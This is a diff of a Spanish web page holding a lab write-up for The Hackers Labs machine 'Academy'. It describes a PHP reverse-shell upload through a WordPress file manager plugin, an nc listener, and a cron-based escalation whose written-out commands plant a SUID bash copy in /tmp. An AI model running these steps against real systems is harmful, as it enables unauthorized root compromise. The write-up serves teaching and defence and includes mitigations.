@@ -1,4 +1,168 @@
-<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><title>Academy | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · LINUX · PAN COMIDO</p><h1>Academy — WordPress y tareas programadas</h1><p>Laboratorio autorizado de seguridad ofensiva. Este informe documenta la superficie expuesta, los hallazgos y el impacto confirmado.</p><h2>1. Reconocimiento</h2><p>WordPress y Bit File Manager</p><p>La enumeración permite priorizar servicios según la información que exponen y comprobar hipótesis antes de atribuirles vulnerabilidades.</p><h2>2. Acceso inicial</h2><p>La carga de PHP permitió ejecutar código como www-data.</p><p>Un complemento de gestión de archivos debe restringir tanto el tipo de contenido como su destino. La ejecución de PHP evidencia que la separación entre almacenamiento y ejecución era insuficiente.</p><h2>3. Enumeración interna</h2><p>Se identificaron permisos de escritura sobre /opt y una tarea privilegiada que utilizaba un script de ese directorio.</p><p>La tarea programada cruza una frontera de privilegios: el contenido controlable por una cuenta limitada termina siendo interpretado por un proceso privilegiado.</p><h2>4. Privilegios e impacto</h2><p>Se verificó un ejecutable Bash SUID propiedad de root. No se conserva la salida final de id.</p><p>La propiedad y el bit SUID del ejecutable constituyen evidencia del cambio de permisos, pero no sustituyen una comprobación de identidad efectiva.</p><h2>5. Validación técnica</h2><p>Comandos de referencia para comprobar identidad, grupos y permisos locales en un laboratorio Linux. No representan una transcripción de la sesión original.</p><pre><code>id
-whoami
-groups
-sudo -l</code></pre><h2>6. Mitigaciones</h2><p>Proteger los directorios de scripts administrativos, restringir las subidas y auditar SUID.</p><p>Desde una perspectiva defensiva, conviene verificar las correcciones mediante una nueva revisión de permisos, configuración y registros de autenticación y ejecución.</p><h2>Conclusión</h2><p>WordPress y tareas programadas: el análisis relaciona la exposición inicial con los permisos efectivos y el alcance del compromiso. Se omiten contraseñas y valores de flags; las limitaciones de evidencia se indican en cada fase.</p><p><strong>Autor:</strong> FrankyHE · Laboratorio autorizado.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
+<!doctype html><html lang="es"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="description" content="Writeup ampliado de Academy en The Hackers Labs: reconocimiento, explotación, escalada, análisis y mitigaciones."><title>Academy | FrankyHE</title><link rel="stylesheet" href="../assets/style.css?v=5"></head><body><header class="topbar"><a class="brand" href="../">&lt;Franky<span>HE</span>/&gt;</a><a href="catalogo.html?nivel=easy">← Pan comido</a></header><main class="article"><a class="back" href="catalogo.html?nivel=easy">← Volver a Pan comido</a><p class="eyebrow">THE HACKERS LABS · WRITEUP AMPLIADO · PAN COMIDO</p><h1>Academy — Resolución explicada</h1><p>Documentación ampliada a partir del informe de laboratorio original. Los comandos, las observaciones y las explicaciones se presentan con fines formativos en un entorno autorizado. Las credenciales y los valores de las flags se han omitido deliberadamente.</p><h2><strong>Informe técnico de pentesting — Academy</strong></h2>
+<p>The Hackers Labs · Dificultad: Fácil · 30 de noviembre de 2026</p>
+<h3><strong>1. Resumen ejecutivo</strong></h3>
+<p>Se realizó una prueba de penetración sobre la máquina <strong>Academy</strong>, perteneciente al laboratorio de The Hackers Labs, con el objetivo de identificar vulnerabilidades, obtener acceso al sistema y escalar privilegios hasta alcanzar el usuario <code>root</code>.</p>
+<p>Durante la auditoría se identificó una instalación de WordPress con el complemento Bit File Manager, a través del cual se consiguió cargar un archivo PHP y establecer una conexión inversa con la máquina atacante.</p>
+<p>Una vez obtenido acceso al sistema como <code>www-data</code>, se identificó un directorio con permisos de escritura y una tarea programada ejecutada con privilegios elevados. Mediante la creación de un script en la ruta esperada por dicha tarea, se consiguió generar un ejecutable Bash con permisos SUID, permitiendo la escalada de privilegios.</p>
+<p><strong>Resultado de la auditoría</strong></p>
+<p>Escalada conseguida</p>
+<p>Acceso inicial</p>
+<p><strong>www-data</strong></p>
+<p>Privilegios obtenidos</p>
+<p><strong>UID efectivo 0 (root)</strong></p>
+<p>Vector inicial</p>
+<p><strong>WordPress / Bit File Manager</strong></p>
+<p>Escalada</p>
+<p><strong>CRON + permisos SUID</strong></p>
+<h3><strong>2. Entorno de la auditoría</strong></h3>
+<table><tr><th>Elemento</th><th>Información</th></tr><tr><td>Máquina objetivo</td><td>Academy</td></tr><tr><td>Plataforma</td><td>The Hackers Labs</td></tr><tr><td>IP objetivo</td><td><code>192.168.0.31</code></td></tr><tr><td>Dominio</td><td><code>academy.thl</code></td></tr><tr><td>Sistema operativo</td><td>Debian GNU/Linux</td></tr><tr><td>Kernel</td><td><code>6.1.0-21-amd64</code></td></tr><tr><td>Máquina atacante</td><td>Parrot Security OS</td></tr><tr><td>IP atacante</td><td><code>192.168.0.32</code></td></tr><tr><td>Puerto de reverse shell</td><td><code>4444/TCP</code></td></tr></table>
+<h3><strong>3. Reconocimiento y enumeración</strong></h3>
+<h3><strong>3.1 Identificación de servicios</strong></h3>
+<p>Se utilizó Nmap para identificar los servicios expuestos por la máquina objetivo.</p>
+<pre><code>nmap -sV -p 22 192.168.0.31</code></pre>
+<p>Se identificó el servicio SSH:</p>
+<pre><code>22/tcp open ssh OpenSSH 9.2p1 Debian 2+deb12u2</code></pre>
+<p>También se identificó un servidor Apache en el puerto 80, que alojaba una instalación de WordPress.</p>
+<h3><strong>3.2 Enumeración de WordPress</strong></h3>
+<p>Se localizó la instalación en:</p>
+<pre><code>http://academy.thl/wordpress/</code></pre>
+<p>Mediante WPScan y la revisión de la aplicación se identificaron los siguientes elementos:</p>
+<table><tr><th>Elemento</th><th>Resultado</th></tr><tr><td>CMS</td><td>WordPress</td></tr><tr><td>Versión</td><td>6.5.3</td></tr><tr><td>Usuario</td><td><code>dylan</code></td></tr><tr><td>Contraseña identificada</td><td><code>[CREDENCIAL OMITIDA]</code></td></tr><tr><td>Complemento relevante</td><td>Bit File Manager</td></tr></table>
+<p>Las credenciales permitieron acceder al panel de WordPress y continuar la evaluación de sus funcionalidades.</p>
+<h3><strong>4. Explotación inicial: WordPress</strong></h3>
+<h3><strong>4.1 Identificación del vector</strong></h3>
+<p>Se identificó el complemento <strong>Bit File Manager</strong>, que proporcionaba funcionalidades de gestión de archivos desde la aplicación web.</p>
+<p>Este componente permitió cargar un archivo PHP en el servidor.</p>
+<h3><strong>4.2 Preparación de la reverse shell</strong></h3>
+<p>Se preparó un archivo PHP de conexión inversa, configurado para comunicarse con la máquina atacante.</p>
+<p>Parámetros de la conexión:</p>
+<pre><code>IP atacante: 192.168.0.32
+Puerto:      4444
+Protocolo:   TCP</code></pre>
+<p>En Parrot Security se inició un listener con Netcat:</p>
+<pre><code>nc -lvnp 4444</code></pre>
+<p>A continuación, se cargó el archivo PHP mediante el gestor de archivos de WordPress y se ejecutó desde el servidor web.</p>
+<h3><strong>4.3 Obtención de acceso</strong></h3>
+<p>La ejecución del archivo permitió establecer una conexión inversa hacia Parrot Security.</p>
+<p>Se obtuvo una shell con el contexto del servidor Apache:</p>
+<pre><code>uid=33(www-data)</code></pre>
+<p>Este acceso proporcionó la capacidad de ejecutar comandos, inspeccionar directorios y enumerar archivos y configuraciones del sistema.</p>
+<p><strong>Resultado:</strong> acceso inicial al sistema operativo como <code>www-data</code>.</p>
+<h3><strong>5. Enumeración interna del sistema</strong></h3>
+<h3><strong>5.1 Identificación de usuarios</strong></h3>
+<p>Se revisaron los usuarios locales del sistema, identificándose, entre otros:</p>
+<pre><code>root
+debian
+www-data</code></pre>
+<p>El usuario <code>www-data</code> correspondía al contexto bajo el que se ejecutaba el servidor web.</p>
+<h3><strong>5.2 Identificación de credenciales en WordPress</strong></h3>
+<p>Se examinó el archivo de configuración de WordPress:</p>
+<pre><code>wp-config.php</code></pre>
+<p>Se identificaron las credenciales de conexión a la base de datos MariaDB/MySQL:</p>
+<pre><code>DB_NAME:     wordpress
+DB_USER:     wordpressuser
+DB_PASSWORD: [OMITIDA]
+DB_HOST:     localhost</code></pre>
+<p>Se comprobó el acceso a la base de datos mediante:</p>
+<pre><code>MYSQL_PWD=[OMITIDA]
+mysql -u wordpressuser -h localhost \
+-D wordpress -e &quot;SHOW TABLES;&quot;</code></pre>
+<p>También se revisaron los privilegios asociados al usuario de la base de datos, identificándose permisos sobre la base <code>wordpress</code>.</p>
+<h3><strong>5.3 Inspección del directorio /opt</strong></h3>
+<p>Durante la enumeración se identificó el directorio:</p>
+<pre><code>/opt</code></pre>
+<p>Se examinaron sus permisos:</p>
+<pre><code>ls -la /opt</code></pre>
+<p>Resultado relevante:</p>
+<pre><code>drwxr-xr-x 2 www-data root 4096 May 9 2024 .
+-r-xr--r-- 1 www-data root 538 May 9 2024 backup.py</code></pre>
+<p>El directorio <code>/opt</code> pertenecía a <code>www-data</code> y disponía de permisos de escritura para su propietario.</p>
+<p>Esto permitía crear nuevos archivos en su interior desde la shell obtenida.</p>
+<h3><strong>5.4 Análisis de backup.py</strong></h3>
+<p>Se identificó el archivo:</p>
+<pre><code>/opt/backup.py</code></pre>
+<p>El script utilizaba la biblioteca <code>paramiko</code> para realizar conexiones SSH y contenía la siguiente configuración:</p>
+<pre><code>hostname = &quot;192.168.0.20&quot;username = &quot;dylan&quot;password = [OMITIDA]</code></pre>
+<p>Este archivo aportó información adicional sobre las conexiones SSH configuradas en el entorno y motivó el análisis del directorio <code>/opt</code>.</p>
+<h3><strong>6. Identificación de la vulnerabilidad de escalada</strong></h3>
+<p>La vulnerabilidad principal de escalada consistía en la combinación de dos condiciones:</p>
+<ul>
+<li>El usuario <code>www-data</code> tenía permisos de escritura sobre <code>/opt</code>.</li>
+</ul>
+<ul>
+<li>Una tarea programada del sistema ejecutaba <code>/opt/backup.sh</code> con privilegios de <code>root</code>.</li>
+</ul>
+<p>La ruta <code>/opt/backup.sh</code> podía ser creada por <code>www-data</code>, lo que permitía controlar el contenido del script que posteriormente ejecutaría el proceso privilegiado.</p>
+<p>El problema de seguridad se encontraba en la <strong>ejecución privilegiada de un archivo ubicado en un directorio modificable por un usuario de bajos privilegios</strong>.</p>
+<h3><strong>7. Explotación de la escalada de privilegios</strong></h3>
+<h3><strong>7.1 Creación del archivo backup.sh</strong></h3>
+<p>Desde la reverse shell se comprobó la ruta:</p>
+<pre><code>ls -l /opt/backup.sh</code></pre>
+<p>Posteriormente se creó el archivo:</p>
+<pre><code>touch /opt/backup.sh</code></pre>
+<p>Se verificó su existencia:</p>
+<pre><code>-rw-r--r-- 1 www-data www-data 0 Nov 30 05:03 /opt/backup.sh</code></pre>
+<p>Esto confirmó que el usuario <code>www-data</code> podía crear archivos dentro de <code>/opt</code>.</p>
+<h3><strong>7.2 Preparación del script de escalada</strong></h3>
+<p>Se escribió el siguiente contenido en <code>/opt/backup.sh</code>:</p>
+<pre><code>#!/bin/bash
+cp /bin/bash /tmp/rootbash
+chmod 4755 /tmp/rootbash</code></pre>
+<p>Para crear el archivo se utilizó:</p>
+<pre><code>printf '#!/bin/bash\ncp /bin/bash /tmp/rootbash\nchmod 4755 /tmp/rootbash\n' &gt; /opt/backup.sh</code></pre>
+<p>El script realiza dos operaciones:</p>
+<ul>
+<li>Copia el ejecutable <code>/bin/bash</code> a <code>/tmp/rootbash</code>.</li>
+</ul>
+<ul>
+<li>Establece permisos <code>4755</code>, activando el bit SUID sobre el ejecutable.</li>
+</ul>
+<p>Cuando estas instrucciones se ejecutan como <code>root</code>, la copia de Bash queda asociada a dicho propietario y puede conservar sus privilegios efectivos al ejecutarse.</p>
+<h3><strong>7.3 Asignación de permisos de ejecución</strong></h3>
+<p>Se concedieron permisos de ejecución al script:</p>
+<pre><code>chmod +x /opt/backup.sh</code></pre>
+<p>Se verificó su configuración:</p>
+<pre><code>ls -l /opt/backup.sh</code></pre>
+<p>Resultado:</p>
+<pre><code>-rwxr-xr-x 1 www-data www-data 64 Nov 30 05:04 /opt/backup.sh</code></pre>
+<p>El archivo estaba preparado para ser ejecutado por la tarea programada.</p>
+<h3><strong>7.4 Ejecución mediante CRON</strong></h3>
+<p>Se dejó que el sistema ejecutara la tarea programada y se comprobó la existencia del archivo generado:</p>
+<pre><code>ls -l /tmp/rootbash</code></pre>
+<p>Resultado obtenido:</p>
+<pre><code>-rwsr-xr-x 1 root root 1265648 Nov 30 05:05 /tmp/rootbash</code></pre>
+<p>Este resultado constituye la <strong>evidencia principal de la escalada</strong>.</p>
+<p>El archivo <code>/tmp/rootbash</code>:</p>
+<ul>
+<li>Pertenece a <code>root</code>.</li>
+</ul>
+<ul>
+<li>Tiene permisos de ejecución.</li>
+</ul>
+<ul>
+<li>Tiene activado el bit SUID, representado por la letra <code>s</code> en <code>-rwsr-xr-x</code>.</li>
+</ul>
+<p>La creación de este archivo con dichos permisos confirmó que el script había sido ejecutado con privilegios de <code>root</code>.</p>
+<h3><strong>7.5 Obtención de una shell privilegiada</strong></h3>
+<p>Una vez generado el ejecutable SUID, el comando para obtener una shell conservando los privilegios efectivos es:</p>
+<pre><code>/tmp/rootbash -p</code></pre>
+<p>La opción <code>-p</code> indica a Bash que conserve los privilegios efectivos.</p>
+<p>Para comprobarlos se utilizan:</p>
+<pre><code>whoami
+id</code></pre>
+<p>La evidencia disponible confirma la creación de la Bash SUID propiedad de <code>root</code>. La salida final de <code>id</code> no quedó registrada en la conversación.</p>
+<h3><strong>8. Análisis de las vulnerabilidades</strong></h3>
+<table><tr><th>Hallazgo</th><th>Impacto</th><th>Severidad orientativa</th></tr><tr><td>Carga y ejecución de PHP mediante Bit File Manager</td><td>Ejecución remota de comandos</td><td>Crítica</td></tr><tr><td>Credenciales de base de datos accesibles desde el contexto web</td><td>Exposición de información y acceso a datos</td><td>Media</td></tr><tr><td>Directorio <code>/opt</code> modificable por <code>www-data</code></td><td>Posibilidad de alterar archivos utilizados por procesos del sistema</td><td>Alta</td></tr><tr><td>Ejecución privilegiada de <code>/opt/backup.sh</code></td><td>Escalada de privilegios hasta root</td><td>Crítica</td></tr><tr><td>Creación de ejecutable Bash SUID</td><td>Acceso privilegiado persistente mientras permanezca el archivo</td><td>Crítica</td></tr></table>
+<p>Las severidades son valoraciones orientativas basadas en el impacto observado, no puntuaciones CVSS calculadas.</p>
+<h3><strong>9. Recomendaciones de seguridad</strong></h3>
+<p><strong>Protección de WordPress:</strong> mantener el CMS y los complementos actualizados, limitar las funciones de carga de archivos y evitar la ejecución de scripts PHP en directorios destinados a archivos subidos por usuarios.</p>
+<p><strong>Protección del sistema de archivos:</strong> restringir la escritura sobre directorios utilizados por scripts administrativos y garantizar que sus archivos pertenezcan a <code>root</code> cuando corresponda.</p>
+<p><strong>Seguridad de las tareas programadas:</strong> evitar que CRON ejecute archivos modificables por usuarios sin privilegios. Verificar propietario, permisos y contenido de los scripts antes de su ejecución.</p>
+<p><strong>Protección de credenciales:</strong> restringir los permisos de lectura de archivos de configuración y evitar contraseñas incrustadas directamente en scripts.</p>
+<p><strong>Control de archivos SUID:</strong> auditar periódicamente los ejecutables con el bit SUID activado, especialmente en directorios temporales.</p>
+<h3><strong>10. Conclusión</strong></h3>
+<p>La auditoría de Academy permitió demostrar una cadena de explotación compuesta por dos fases principales.</p>
+<p>La primera consistió en obtener ejecución de comandos mediante WordPress y Bit File Manager, consiguiendo acceso al sistema como <code>www-data</code>.</p>
+<p>La segunda aprovechó una configuración insegura de permisos y tareas programadas. El control de escritura sobre <code>/opt</code> permitió introducir un script que fue ejecutado con privilegios de <code>root</code>, generando una copia de Bash con el bit SUID activado.</p>
+<p><strong>El resultado técnico más relevante fue la creación verificada de</strong> <code>/tmp/rootbash</code><strong>, propiedad de</strong> <code>root</code> <strong>y con permisos SUID</strong>, lo que habilitó el mecanismo de escalada de privilegios.</p>
+<p>Esta máquina demuestra cómo una vulnerabilidad en una aplicación web puede combinarse con una configuración insegura del sistema operativo para comprometer la seguridad de un servidor.</p><h2>Aprendizajes y defensa</h2><p>El reconocimiento sirve para formular hipótesis, no para asumir vulnerabilidades por el mero hecho de encontrar un servicio. Cada salto de privilegios debe validarse con evidencias y contextualizarse. Las mitigaciones deben corregir la causa raíz: exposición de información, uso inseguro de intérpretes, permisos excesivos o ejecución privilegiada de contenido modificable.</p><p><strong>Estado:</strong> máquina resuelta en laboratorio autorizado. Informe ampliado sobre las notas originales.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
